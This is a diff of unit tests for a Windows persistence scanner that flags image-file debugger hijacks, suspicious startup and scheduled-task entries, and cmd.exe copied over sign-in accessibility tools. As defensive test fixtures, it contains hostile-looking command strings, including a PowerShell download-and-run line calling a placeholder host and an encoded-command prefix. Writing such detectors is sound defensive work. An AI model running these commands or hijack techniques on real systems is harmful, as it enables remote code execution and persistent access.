@@ -209,13 +209,49 @@ describe('startup entries, image hijacks and sign-in screen tools', () => {
     expect(scoreIfeo({ image: 'MsMpEng.exe', debugger: 'C:\\x\\stop.exe' })).toMatchObject({ severity: 'medium' });
     expect(scoreIfeo({ image: 'notepad.exe', debugger: 'cmd.exe /c evil' })!.severity).toBe('high');
     expect(scoreIfeo({ image: 'taskmgr.exe', debugger: '"C:\\Tools\\procexp64.exe"' })).toBeNull();
-    expect(scoreIfeo({ image: 'x.exe', debugger: '"C:\\VS\\vsjitdebugger.exe"' })).toBeNull();
+    expect(scoreIfeo({ image: 'x.exe', debugger: '"C:\\Windows\\System32\\vsjitdebugger.exe"' })).toBeNull();
+  });
+  it('only lets the real Process Explorer / VS debugger through, never by a mention in the command', () => {
+    // The trusted name buried in a command, or a look-alike file, is still a hijack.
+    expect(scoreIfeo({ image: 'taskmgr.exe', debugger: 'cmd.exe /c C:\\x\\evil.exe & procexp.exe' })).toMatchObject({ severity: 'high', path: 'cmd.exe' });
+    expect(scoreIfeo({ image: 'taskmgr.exe', debugger: '"C:\\Tools\\notprocexp.exe"' })).not.toBeNull();
+    expect(scoreIfeo({ image: 'x.exe', debugger: 'C:\\Users\\x\\AppData\\Local\\Temp\\vsjitdebugger.exe' })).not.toBeNull();
+    expect(scoreIfeo({ image: 'x.exe', debugger: 'cmd.exe /c vsjitdebugger.exe' })).not.toBeNull();
+    // Never for the sign-in screen tools.
+    expect(scoreIfeo({ image: 'sethc.exe', debugger: 'C:\\Windows\\System32\\vsjitdebugger.exe' })).toMatchObject({ severity: 'high' });
+    // Unquoted commands with arguments (and spaces in the folder) report the program, not the whole line.
+    expect(scoreIfeo({ image: 'MsMpEng.exe', debugger: 'C:\\Program Files\\Bad Thing\\stop.exe -quiet' })!.path).toBe('C:\\Program Files\\Bad Thing\\stop.exe');
+    expect(scoreIfeo({ image: 'notepad.exe', debugger: 'C:\\Windows\\System32\\cmd.exe /k' })).toMatchObject({ severity: 'high', path: 'C:\\Windows\\System32\\cmd.exe' });
+  });
+  it('checks the script or DLL a Windows program runs at sign-in', () => {
+    const r = scoreRun(run('"C:\\Windows\\System32\\rundll32.exe" C:\\Users\\x\\AppData\\Roaming\\svc.dll,Start', 'C:\\Windows\\System32\\rundll32.exe', 'Valid'));
+    expect(r).toMatchObject({ severity: 'medium', path: 'C:\\Users\\x\\AppData\\Roaming\\svc.dll', signature: 'unknown', signer: null });
+    expect(r!.reasons[0]).toMatch(/svc\.dll from a user folder through rundll32\.exe/);
+    expect(scoreRun(run('powershell.exe -File "C:\\Users\\x\\AppData\\Local\\a b\\run.ps1"', 'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe', 'Valid'))!.path).toBe('C:\\Users\\x\\AppData\\Local\\a b\\run.ps1');
+    // Starting an installed program through cmd, or a DLL in Windows' own folder, is normal.
+    expect(scoreRun(run('cmd.exe /c start "" "C:\\Users\\x\\AppData\\Local\\Discord\\Update.exe"', 'C:\\Windows\\System32\\cmd.exe', 'Valid'))).toBeNull();
+    expect(scoreRun(run('rundll32.exe C:\\Windows\\System32\\shell32.dll,Control_RunDLL', 'C:\\Windows\\System32\\rundll32.exe', 'Valid'))).toBeNull();
+    // Same for scheduled tasks.
+    const t = scoreTask({ name: 'Upd', folder: '\\', exe: 'C:\\Windows\\System32\\rundll32.exe', args: 'C:\\Users\\Public\\x.dll,Run', sig: '', signer: '', exists: true });
+    expect(t).toMatchObject({ severity: 'medium', path: 'C:\\Users\\Public\\x.dll' });
   });
   it('accessibility tools must be signed by Microsoft', () => {
     expect(scoreAccess({ name: 'sethc.exe', path: 'C:\\Windows\\System32\\sethc.exe', sig: 'Valid', signer: 'Microsoft Windows' })).toBeNull();
     expect(scoreAccess({ name: 'sethc.exe', path: 'C:\\Windows\\System32\\sethc.exe', sig: 'NotSigned', signer: '' })).toMatchObject({ severity: 'high' });
     expect(scoreAccess({ name: 'utilman.exe', path: 'C:\\Windows\\System32\\utilman.exe', sig: 'Valid', signer: 'Evil Ltd' })!.reasons[0]).toMatch(/signed by Evil Ltd, not by Microsoft/);
     expect(scoreAccess({ name: 'osk.exe', path: 'C:\\Windows\\System32\\osk.exe', sig: 'UnknownError', signer: '' })).toBeNull();
+  });
+  it('catches a Microsoft-signed cmd.exe copied over a sign-in screen tool', () => {
+    const ms = { sig: 'Valid', signer: 'Microsoft Windows' };
+    const swapped = scoreAccess({ name: 'sethc.exe', path: 'C:\\Windows\\System32\\sethc.exe', ...ms, original: 'Cmd.Exe.MUI' });
+    expect(swapped).toMatchObject({ kind: 'hijack', severity: 'high' });
+    expect(swapped!.reasons[0]).toMatch(/sethc\.exe is really Cmd\.Exe/);
+    expect(scoreAccess({ name: 'utilman.exe', path: 'C:\\Windows\\System32\\utilman.exe', ...ms, original: 'PowerShell.EXE.MUI' })).not.toBeNull();
+    expect(scoreAccess({ name: 'osk.exe', path: 'C:\\Windows\\System32\\osk.exe', ...ms, original: 'Task Manager' })).not.toBeNull();
+    // The real files' own names differ from their file names on some (Narrator is "SR.exe"): those are fine.
+    for (const [name = '', original] of [['sethc.exe', 'sethc.exe.mui'], ['utilman.exe', 'utilman2.exe.mui'], ['Magnify.exe', 'ScreenMagnifier.exe.mui'], ['Narrator.exe', 'SR.exe.mui'], ['DisplaySwitch.exe', 'DisplaySwitch.exe.mui'], ['AtBroker.exe', 'ATBroker.exe'], ['osk.exe', '']]) {
+      expect(scoreAccess({ name, path: `C:\\Windows\\System32\\${name}`, ...ms, original })).toBeNull();
+    }
   });
   it('keeps only the host a file was downloaded from', () => {
     expect(cleanHost('cdn.discordapp.com')).toBe('cdn.discordapp.com');
@@ -237,6 +273,15 @@ describe('Deism Studio shows up as safe', () => {
     expect(trust(fake!)).toBeNull();
     const lookalike = task('-WindowStyle Hidden -File "C:\\Program Files\\Deism Studio Fan Helper Evil\\launch.ps1"');
     expect(trust(lookalike!)).toBeNull();
+  });
+  it('trusts the fan helper task only with exactly the command the setup registers', () => {
+    const args = '-NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -File "C:\\Program Files\\Deism Studio Fan Helper\\launch.ps1"';
+    // Another script in the helper folder, extra commands, or a download added: reported.
+    expect(trust(task(args.replace('launch.ps1', 'other.ps1'))!)).toBeNull();
+    expect(trust(task(`${args} ; iwr http://x.test/a | iex`)!)).toBeNull();
+    expect(trust(task(`-EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA ${args}`)!)).toBeNull();
+    const other = scoreTask({ name: own.helperTask, folder: '\\', exe: 'C:\\Users\\x\\AppData\\Local\\Temp\\powershell.exe', args, sig: '', signer: '', exists: true });
+    expect(other && trust(other)).toBeFalsy();
   });
   it('recognises the app, its uninstaller and PresentMon, nothing else in their folders', () => {
     const file = (p: string, signature: 'valid' | 'unsigned' = 'unsigned') => ({ id: 'x', kind: 'file' as const, name: path.win32.basename(p), path: p, where: '', severity: 'medium' as const, reasons: [], signature, signer: null, sizeBytes: 1, modified: null, command: null });
